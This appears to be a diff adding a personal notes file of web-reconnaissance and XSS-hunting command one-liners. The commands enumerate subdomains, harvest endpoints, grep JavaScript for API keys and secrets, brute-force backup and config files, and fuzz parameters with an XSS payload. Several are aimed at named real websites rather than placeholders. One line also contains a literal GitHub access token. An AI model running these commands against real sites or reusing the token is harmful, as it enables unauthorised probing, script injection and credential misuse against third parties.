@@ -1,0 +1,102 @@
+EndPoint grabber from js file: 
+
+cat js.js | grep -o -E "(https?://www.digitalillustrated.com)?/?[{}a-z0-9A-Z_\.-]{2,}/[{}/a-z0-9A-Z_\.-]+"
+
+
+
+find hidden parameters in javascript files
+
+assetfinder target.com | gau | egrep -v '(.css|.png|.jpeg|.jpg|.svg|.gif|.wolf)' | while read url; do vars=$(curl -s $url | grep -Eo "var [a-zA-Z0-9]+" | sed -e 's,'var','"$url"?',g' -e 's/ //g' | grep -v '.js' | sed 's/.*/&=xss/g'); echo -e "\e[1;33m$url\n\e[1;32m$vars"; done
+
+
+
+
+
+Find Secret token , apikey, etc in js files & source
+echo "url" | assetfinder --subs-only | httprobe | xkeys | grep -v 'Nothing'
+echo "url" | assetfinder --subs-only | httprobe | gau | grep '.js' | xkeys | grep -v 'Nothing' 
+
+
+
+
+dig URL NS
+
+subenum.sh -d target.com       
+
+(file will create in root directory)
+
+
+github-subdomains -d tiqets.com -t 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
+
+So this is the easiest way to find the CORS misconfiguration
+./vulnerability_check subdomains.txt
+
+checking the CNAME of subdomains
+cat tiqets.txt | xargs -n 1 -I{} host -t CNAME {}
+
+
+use amass to get the IP for each subdomain or domain you find using this tool like this:
+
+amass enum -d www.tiqets.com -ip -o results.txt
+
+
+
+use the following command to locate the live domain using httprobe or httpx ---
+
+cat subdomains.txt | httprobe | tee -a alive.txt
+
+
+
+
+Use waybackurls to get more end points. More end points mean more chances of finding XSS ---
+
+cat alive.txt | waybackurls | tee -a endpoint.txt
+
+echo "url" | waybackurls -no-subs | tee urls.txt
+
+python3 paramspider.py --domain https://nl.hardware.info -o /root/Desktop/paramspi_result.txt
+
+cat paramspider_result.txt | Gxss
+
+cat urls.txt | gf xss | sed 's/=.*/=/' | sed 's/URL: //' | sort -u | tee xss-output.txt
+
+cat xss-output.txt | gf xss | sed 's/=.*/=/' | dalfox pipe
+
+
+
+After finding all possible endpoints, I started to fuzz all the parameters to find XSS vulnerabilities with the help of the tool qsreplace. The command used is:
+
+cat endpoint.txt | qsreplace ;1%22%3C! — %3E%3CSvg%20OnLoad=_=confirm,_(document.domain)%3C! — | tee -a xss_fuzz.txt
+
+
+
+
+
+
+From SubEnum Directory: 
+
+./subenum.sh -d target.com
+
+cat target.com.no-2022-10-29.txt | httpx -silent | anew alive.txt > /root/Desktop/alive.txt
+
+
+
+
+In knockpy Directory:
+
+knockpy.py target.com -o /root/Desktop/
+
+
+
+
+
+From Desktop Directoty:
+
+cat v.txt | waybackurls > urlss
+
+command:   wayback_gau_gospider.sh
+
+
+
+
+python3 dirsearch.py -l /root/Desktop/alive.txt -e php,asp,aspx,jsp,py,txt,conf,config,bak,backup,swp,old,db,sqlasp,aspx,aspx~,asp~,py,py~,rb,rb~,php,php~,bak,bkp,cache,cgi,conf,csv,html,inc,jar,js,json,jsp,jsp~,lock,log,rar,old,sql,sql.gz,sql.zip,sql.tar.gz,sql~,swp,swp~,tar,tar.bz2,tar.gz,txt,wadl,zip -i 200 — full-url
